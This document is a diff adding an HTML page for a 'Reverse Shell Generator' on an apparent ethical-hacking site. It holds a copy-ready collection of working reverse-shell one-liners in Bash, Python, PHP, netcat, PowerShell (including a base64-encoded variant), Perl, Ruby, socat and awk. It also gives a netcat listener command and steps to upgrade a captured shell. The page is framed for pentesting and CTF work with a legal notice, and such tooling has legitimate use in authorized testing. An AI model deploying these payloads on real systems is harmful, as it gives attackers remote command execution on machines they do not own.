@@ -1,0 +1,593 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Reverse Shell Generator - EthicalHackHub</title>
+    <link rel="stylesheet" href="styles.css">
+    <style>
+        .shell-hero {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 30%, #2d1b1b 70%, #1a1a2e 100%);
+            padding: 4rem 2rem;
+            text-align: center;
+            border-bottom: 1px solid #333;
+        }
+
+        .shell-hero h1 {
+            font-size: 3rem;
+            background: linear-gradient(135deg, #ff4757, #ff6b6b, #feca57);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 0.75rem;
+        }
+
+        .shell-container {
+            max-width: 1000px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+
+        .warning-banner {
+            background: linear-gradient(135deg, rgba(255, 71, 87, 0.1), rgba(255, 152, 0, 0.1));
+            border: 1px solid #ff4757;
+            border-radius: 12px;
+            padding: 1rem 1.5rem;
+            margin-bottom: 2rem;
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .warning-banner p {
+            color: #ff6b6b;
+            margin: 0;
+            font-size: 0.9rem;
+        }
+
+        .config-panel {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 16px;
+            padding: 1.5rem;
+            margin-bottom: 2rem;
+        }
+
+        .config-panel h3 {
+            color: #00e5ff;
+            margin: 0 0 1.25rem;
+        }
+
+        .config-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 1rem;
+        }
+
+        .input-group {
+            margin-bottom: 0;
+        }
+
+        .input-group label {
+            display: block;
+            color: #aaa;
+            font-size: 0.85rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .input-group input,
+        .input-group select {
+            width: 100%;
+            padding: 0.75rem 1rem;
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 1rem;
+        }
+
+        .input-group input:focus,
+        .input-group select:focus {
+            outline: none;
+            border-color: #00e5ff;
+        }
+
+        .shell-tabs {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 0.5rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .shell-tab {
+            padding: 0.625rem 1.25rem;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid #333;
+            border-radius: 8px;
+            color: #aaa;
+            cursor: pointer;
+            font-size: 0.9rem;
+            transition: all 0.2s;
+        }
+
+        .shell-tab:hover,
+        .shell-tab.active {
+            background: rgba(255, 71, 87, 0.1);
+            border-color: #ff4757;
+            color: #ff4757;
+        }
+
+        .shells-grid {
+            display: grid;
+            gap: 1rem;
+        }
+
+        .shell-card {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 12px;
+            overflow: hidden;
+        }
+
+        .shell-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 1rem 1.25rem;
+            background: rgba(255, 71, 87, 0.1);
+            border-bottom: 1px solid #333;
+        }
+
+        .shell-title {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+        }
+
+        .shell-name {
+            color: #fff;
+            font-weight: 600;
+        }
+
+        .shell-tag {
+            background: rgba(0, 229, 255, 0.2);
+            color: #00e5ff;
+            padding: 0.25rem 0.5rem;
+            border-radius: 4px;
+            font-size: 0.7rem;
+        }
+
+        .copy-btn {
+            background: linear-gradient(135deg, #00e5ff, #00ff87);
+            border: none;
+            border-radius: 6px;
+            color: #000;
+            padding: 0.5rem 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .copy-btn:hover {
+            transform: scale(1.05);
+        }
+
+        .shell-code {
+            padding: 1rem 1.25rem;
+            background: #0d1117;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 0.85rem;
+            color: #00ff87;
+            overflow-x: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+
+        .listener-section {
+            background: linear-gradient(145deg, #1a2e1a, #163e16);
+            border: 1px solid #00ff87;
+            border-radius: 16px;
+            padding: 1.5rem;
+            margin-top: 2rem;
+        }
+
+        .listener-section h3 {
+            color: #00ff87;
+            margin: 0 0 1rem;
+        }
+
+        .listener-code {
+            background: #0d1117;
+            border-radius: 8px;
+            padding: 1rem;
+            font-family: monospace;
+            color: #00ff87;
+        }
+
+        .info-section {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 16px;
+            padding: 1.5rem;
+            margin-top: 2rem;
+        }
+
+        .info-section h3 {
+            color: #feca57;
+            margin: 0 0 1rem;
+        }
+
+        .info-section ul {
+            color: #aaa;
+            padding-left: 1.5rem;
+        }
+
+        .info-section li {
+            margin-bottom: 0.5rem;
+        }
+
+        @media (max-width: 768px) {
+            .shell-hero h1 {
+                font-size: 2rem;
+            }
+
+            .config-grid {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header class="header">
+        <nav class="nav-container">
+            <a href="index.html" class="logo">🔥 EthicalHackHub</a>
+            <div class="nav-links">
+                <a href="index.html">Home</a>
+                <a href="dashboard.html">Dashboard</a>
+                <a href="reverse-shell.html" class="active">Reverse Shell</a>
+                <a href="login.html" class="btn-login">Login</a>
+            </div>
+        </nav>
+    </header>
+
+    <section class="shell-hero">
+        <h1>🔓 Reverse Shell Generator</h1>
+        <p style="color: #aaa; max-width: 600px; margin: 0 auto;">Generate reverse shell payloads for ethical pentesting
+            and CTF challenges.</p>
+    </section>
+
+    <div class="shell-container">
+        <div class="warning-banner">
+            <span style="font-size: 1.5rem;">⚠️</span>
+            <p><strong>Legal Notice:</strong> Only use these shells on systems you have explicit permission to test.
+                Unauthorized access is illegal!</p>
+        </div>
+
+        <!-- Configuration Panel -->
+        <div class="config-panel">
+            <h3>⚙️ Configuration</h3>
+            <div class="config-grid">
+                <div class="input-group">
+                    <label>Your IP Address (LHOST)</label>
+                    <input type="text" id="lhost" value="10.10.14.1" placeholder="Your IP">
+                </div>
+                <div class="input-group">
+                    <label>Listening Port (LPORT)</label>
+                    <input type="number" id="lport" value="4444" placeholder="Port">
+                </div>
+                <div class="input-group">
+                    <label>Shell Type</label>
+                    <select id="shellType">
+                        <option value="sh">/bin/sh</option>
+                        <option value="bash" selected>/bin/bash</option>
+                        <option value="zsh">/bin/zsh</option>
+                        <option value="cmd">cmd.exe</option>
+                        <option value="powershell">PowerShell</option>
+                    </select>
+                </div>
+            </div>
+        </div>
+
+        <!-- Shell Category Tabs -->
+        <div class="shell-tabs">
+            <button class="shell-tab active" onclick="filterShells('all')">All</button>
+            <button class="shell-tab" onclick="filterShells('bash')">Bash</button>
+            <button class="shell-tab" onclick="filterShells('python')">Python</button>
+            <button class="shell-tab" onclick="filterShells('php')">PHP</button>
+            <button class="shell-tab" onclick="filterShells('nc')">Netcat</button>
+            <button class="shell-tab" onclick="filterShells('powershell')">PowerShell</button>
+            <button class="shell-tab" onclick="filterShells('other')">Other</button>
+        </div>
+
+        <!-- Shells Grid -->
+        <div class="shells-grid" id="shellsGrid">
+            <!-- Bash -->
+            <div class="shell-card" data-category="bash">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Bash TCP</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code" data-template="bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1"></div>
+            </div>
+
+            <div class="shell-card" data-category="bash">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Bash UDP</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code" data-template="bash -i >& /dev/udp/{LHOST}/{LPORT} 0>&1"></div>
+            </div>
+
+            <div class="shell-card" data-category="bash">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Bash -c</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code" data-template="bash -c 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1'"></div>
+            </div>
+
+            <!-- Python -->
+            <div class="shell-card" data-category="python">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Python 3</span>
+                        <span class="shell-tag">Cross-platform</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((&quot;{LHOST}&quot;,{LPORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([&quot;{SHELL}&quot;,&quot;-i&quot;])'">
+                </div>
+            </div>
+
+            <div class="shell-card" data-category="python">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Python 2</span>
+                        <span class="shell-tag">Legacy</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((&quot;{LHOST}&quot;,{LPORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([&quot;{SHELL}&quot;,&quot;-i&quot;])'">
+                </div>
+            </div>
+
+            <!-- PHP -->
+            <div class="shell-card" data-category="php">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">PHP exec</span>
+                        <span class="shell-tag">Web</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="php -r '$sock=fsockopen(&quot;{LHOST}&quot;,{LPORT});exec(&quot;{SHELL} -i <&3 >&3 2>&3&quot;);'">
+                </div>
+            </div>
+
+            <div class="shell-card" data-category="php">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">PHP proc_open</span>
+                        <span class="shell-tag">Web</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="php -r '$sock=fsockopen(&quot;{LHOST}&quot;,{LPORT});$proc=proc_open(&quot;{SHELL}&quot;,array(0=>$sock,1=>$sock,2=>$sock),$pipes);'">
+                </div>
+            </div>
+
+            <!-- Netcat -->
+            <div class="shell-card" data-category="nc">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Netcat Traditional</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code" data-template="nc -e {SHELL} {LHOST} {LPORT}"></div>
+            </div>
+
+            <div class="shell-card" data-category="nc">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Netcat OpenBSD</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|{SHELL} -i 2>&1|nc {LHOST} {LPORT} >/tmp/f"></div>
+            </div>
+
+            <div class="shell-card" data-category="nc">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Ncat SSL</span>
+                        <span class="shell-tag">Encrypted</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code" data-template="ncat --ssl {LHOST} {LPORT} -e {SHELL}"></div>
+            </div>
+
+            <!-- PowerShell -->
+            <div class="shell-card" data-category="powershell">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">PowerShell TCP</span>
+                        <span class="shell-tag">Windows</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="powershell -nop -c &quot;$client = New-Object System.Net.Sockets.TCPClient('{LHOST}',{LPORT});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()&quot;">
+                </div>
+            </div>
+
+            <div class="shell-card" data-category="powershell">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">PowerShell Base64</span>
+                        <span class="shell-tag">Windows</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACcAewBMAEgATwBTAFQAfQAnACwAewBMAFAATwBSAFQAfQApAA==">
+                </div>
+            </div>
+
+            <!-- Other -->
+            <div class="shell-card" data-category="other">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Perl</span>
+                        <span class="shell-tag">Cross-platform</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="perl -e 'use Socket;$i=&quot;{LHOST}&quot;;$p={LPORT};socket(S,PF_INET,SOCK_STREAM,getprotobyname(&quot;tcp&quot;));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,&quot;>&S&quot;);open(STDOUT,&quot;>&S&quot;);open(STDERR,&quot;>&S&quot;);exec(&quot;{SHELL} -i&quot;);};'">
+                </div>
+            </div>
+
+            <div class="shell-card" data-category="other">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Ruby</span>
+                        <span class="shell-tag">Cross-platform</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="ruby -rsocket -e'f=TCPSocket.open(&quot;{LHOST}&quot;,{LPORT}).to_i;exec sprintf(&quot;{SHELL} -i <&%d >&%d 2>&%d&quot;,f,f,f)'">
+                </div>
+            </div>
+
+            <div class="shell-card" data-category="other">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">Socat</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="socat TCP:{LHOST}:{LPORT} EXEC:{SHELL},pty,stderr,setsid,sigint,sane"></div>
+            </div>
+
+            <div class="shell-card" data-category="other">
+                <div class="shell-header">
+                    <div class="shell-title">
+                        <span class="shell-name">AWK</span>
+                        <span class="shell-tag">Linux</span>
+                    </div>
+                    <button class="copy-btn" onclick="copyShell(this)">📋 Copy</button>
+                </div>
+                <div class="shell-code"
+                    data-template="awk 'BEGIN {s = &quot;/inet/tcp/0/{LHOST}/{LPORT}&quot;; while(42) { do{ printf &quot;shell>&quot; |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != &quot;exit&quot;) close(s); }}' /dev/null">
+                </div>
+            </div>
+        </div>
+
+        <!-- Listener Section -->
+        <div class="listener-section">
+            <h3>🎧 Start Listener</h3>
+            <p style="color: #aaa; margin-bottom: 1rem;">Run this command on your machine before executing the reverse
+                shell:</p>
+            <div class="listener-code" id="listenerCode">nc -lvnp 4444</div>
+            <p style="color: #888; margin-top: 0.75rem; font-size: 0.85rem;">
+                For better shell: <code style="color: #00ff87;">rlwrap nc -lvnp 4444</code> |
+                SSL: <code style="color: #00ff87;">ncat --ssl -lvnp 4444</code>
+            </p>
+        </div>
+
+        <!-- Shell Upgrade Info -->
+        <div class="info-section">
+            <h3>⬆️ Upgrade Your Shell (TTY)</h3>
+            <p style="color: #aaa; margin-bottom: 1rem;">After getting a shell, upgrade it to fully interactive TTY:</p>
+            <ol style="color: #aaa; padding-left: 1.5rem;">
+                <li><code style="color: #00ff87;">python3 -c 'import pty; pty.spawn("/bin/bash")'</code></li>
+                <li>Press <code>Ctrl+Z</code> to background</li>
+                <li><code style="color: #00ff87;">stty raw -echo; fg</code></li>
+                <li><code style="color: #00ff87;">export TERM=xterm</code></li>
+            </ol>
+        </div>
+    </div>
+
+    <footer
+        style="background: #0d1117; padding: 2rem; text-align: center; border-top: 1px solid #333; margin-top: 2rem;">
+        <p style="color: #666;">© 2026 EthicalHackHub. Use Responsibly! 🔓</p>
+    </footer>
+
+    <script>
+        function updateShells() {
+            const lhost = document.getElementById('lhost').value || '10.10.14.1';
+            const lport = document.getElementById('lport').value || '4444';
+            const shellType = document.getElementById('shellType').value;
+
+            const shellMap = {
+                'sh': '/bin/sh',
+                'bash': '/bin/bash',
+                'zsh': '/bin/zsh',
+                'cmd': 'cmd.exe',
+                'powershell': 'powershell.exe'
+            };
+            const shell = shellMap[shellType];
+
+            document.querySelectorAll('.shell-code').forEach(el => {
+                const template = el.dataset.template;
+                el.textContent = template
+                    .replace(/{LHOST}/g, lhost)
+                    .replace(/{LPORT}/g, lport)
+                    .replace(/{SHELL}/g, shell);
+            });
+
+            document.getElementById('listenerCode').textContent = `nc -lvnp ${lport}`;
+        }
+
+        function copyShell(btn) {
+            const code = btn.closest('.shell-card').querySelector('.shell-code').textContent;
+            navigator.clipboard.writeText(code);
+            btn.textContent = '✅ Copied!';
+            setTimeout(() => { btn.textContent = '📋 Copy'; }, 2000);
+        }
+
+        function filterShells(category) {
+            document.querySelectorAll('.shell-tab').forEach(t => t.classList.remove('active'));
+            event.target.classList.add('active');
+
+            document.querySelectorAll('.shell-card').forEach(card => {
+                if (category === 'all' || card.dataset.category === category) {
+                    card.style.display = 'block';
+                } else {
+                    card.style.display = 'none';
+                }
+            });
+        }
+
+        // Initialize
+        document.getElementById('lhost').addEventListener('input', updateShells);
+        document.getElementById('lport').addEventListener('input', updateShells);
+        document.getElementById('shellType').addEventListener('change', updateShells);
+        updateShells();
+    </script>
+</body>
+
+</html>
